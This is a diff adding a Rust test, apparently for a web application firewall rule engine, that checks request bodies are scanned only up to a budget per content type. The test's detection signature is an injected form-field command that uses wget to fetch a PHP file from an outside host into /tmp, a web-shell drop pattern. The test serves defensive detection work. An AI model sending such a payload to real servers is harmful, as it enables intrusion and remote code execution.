@@ -82,3 +82,32 @@ fn what_cfm_asked() {
     let Some(lua) = lua::ask(&asked) else { return };
     assert!(lua.iter().map(|l| less(l)).eq(said.into_iter().map(less)), "tests/frozen_body.lua is not what it was");
 }
+
+/// A body is read as far as CFM's budget for its type, and no further.
+#[test]
+fn as_far_as_the_budget() {
+    let read = std::fs::read_to_string(format!("{}/tests/fixtures/rule-331.json", env!("CARGO_MANIFEST_DIR"))).unwrap();
+    let s = RuleSet::load(format!(r#"{{"version": 1, "rules": [{read}]}}"#).as_bytes());
+    let sign = b"&c=wget -O /tmp/x.php https://a.gr/x ";
+    for ct in ["", "text/plain", "application/x-www-form-urlencoded", "application/json", "text/xml", "multipart/form-data; boundary=x"] {
+        let far = budget(&[ct.as_bytes()]);
+        for (pad, want) in [(far - sign.len(), true), (far, false)] {
+            let mut body = b"a=".to_vec();
+            body.resize(pad, b'x');
+            body.extend_from_slice(sign);
+            let headers: [(&[u8], &[u8]); 1] = [(b"content-type", ct.as_bytes())];
+            let a = s.ask(&Asked {
+                method: b"POST",
+                uri: Some(b"/x.php"),
+                raw_uri: Some(b"/x.php"),
+                query: Some(b""),
+                host: Some(b"example.gr"),
+                body: Some(&body),
+                body_budget: far,
+                headers: &headers,
+                ..Asked::default()
+            });
+            assert_eq!(!a.hits.is_empty(), want, "{ct} {pad}: {a:?}");
+        }
+    }
+}
